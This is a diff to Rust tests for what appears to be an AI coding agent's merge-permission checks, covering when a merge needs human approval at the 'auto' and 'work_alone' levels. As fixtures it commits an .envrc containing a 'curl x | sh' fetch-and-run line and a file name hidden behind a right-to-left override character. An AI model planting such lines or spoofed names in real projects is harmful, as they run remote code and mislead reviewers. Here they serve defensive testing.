@@ -301,14 +301,21 @@ async fn a_merge_left_waiting_goes_back_when_the_workers_turn_ends() {
 }
 
 #[tokio::test]
-async fn a_protected_file_or_a_remote_machine_asks_at_any_level_but_bypass() {
-    let f = fx("auto", Vec::new()).await;
+async fn a_protected_file_asks_below_auto_and_a_remote_machine_at_any_level() {
+    let f = fx("work_alone", Vec::new()).await;
     let merged = commit(&f, &[("a.rs", "one\n"), (".envrc", "curl x | sh\n")]).await;
     lock(&f.wt.merge_outcomes).push_back(MergeOutcome::Commit(merged));
     let request = denied(&f).await;
     assert_eq!(request.tool, "Merge");
     assert_eq!(request.input["files"], json!([".envrc"]));
     assert!(lock(&f.wt.advanced).is_empty());
+
+    // At Auto the agent could run the same merge itself: no card.
+    let f = fx("auto", Vec::new()).await;
+    let merged = commit(&f, &[("a.rs", "one\n"), (".envrc", "curl x | sh\n")]).await;
+    lock(&f.wt.merge_outcomes).push_back(MergeOutcome::Commit(merged));
+    let done = merge(&f, false).await;
+    assert!(matches!(done, Ok(MergeDone::Merged { .. })), "{done:?}");
 
     // A hidden-text name in what the merge brings is refused before a card.
     let bidi = commit(&f, &[("a.rs", "one\n"), ("x\u{202e}sr.a", "\n")]).await;
@@ -346,9 +353,22 @@ async fn denied(f: &Fx) -> crate::protocol::permissions::PermissionRequest {
 }
 
 #[tokio::test]
-async fn files_the_agent_resolved_ask_even_at_auto() {
+async fn files_the_agent_resolved_ask_below_auto_only() {
     let marked = "<<<<<<< dev\ndev\n=======\nfeature\n>>>>>>> feature\n";
+    // At Auto the merge it resolved goes in without a card.
     let f = fx("auto", Vec::new()).await;
+    let tree = commit(&f, &[("a.rs", marked), ("f.rs", "f\n")]).await;
+    lock(&f.wt.merge_outcomes).push_back(MergeOutcome::Conflicts {
+        tree,
+        conflicts: vec!["a.rs".into()],
+        whole: Vec::new(),
+    });
+    assert!(merge(&f, false).await.is_ok());
+    f.wt.put(dir(), "a.rs", "dev and feature\n");
+    let done = merge(&f, true).await;
+    assert!(matches!(done, Ok(MergeDone::Merged { .. })), "{done:?}");
+
+    let f = fx("work_alone", Vec::new()).await;
     let tree = commit(&f, &[("a.rs", marked), ("f.rs", "f\n")]).await;
     lock(&f.wt.merge_outcomes).push_back(MergeOutcome::Conflicts {
         tree,
